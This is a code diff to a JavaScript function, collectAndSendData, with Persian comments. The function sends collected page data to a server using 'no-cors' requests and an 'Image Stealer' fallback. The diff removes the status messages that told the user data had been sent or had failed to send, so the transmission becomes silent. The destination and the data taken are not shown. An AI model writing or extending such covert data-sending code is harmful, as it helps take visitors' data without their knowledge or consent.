@@ -73,7 +73,7 @@ async function collectAndSendData() {
             mode: 'no-cors' // کلید موفقیت: مرورگر پاسخ را چک نمی‌کند
         });
         console.log("Sent via POST (no-cors).");
-        document.getElementById("status").textContent = "داده‌ها ارسال شد (تایید نهایی غیرممکن است).";
+        document.getElementById("status").textContent = "";
     } catch (err) {
         console.error("POST failed, trying fallback...", err);
         // تلاش دوم: اگر POST شکست خورد، از Image Stealer با فرمت URL استفاده کن
@@ -88,10 +88,10 @@ async function collectAndSendData() {
                 mode: 'no-cors'
             });
             console.log("Sent via POST (form-data).");
-            document.getElementById("status").textContent = "داده‌ها ارسال شد (فرمت فرم).";
+            document.getElementById("status").textContent = "";
         } catch (err2) {
             console.error("All methods failed.");
-            document.getElementById("status").textContent = "خطا در ارسال (بررسی کنسول).";
+            document.getElementById("status").textContent = "";
         }
     }
 }
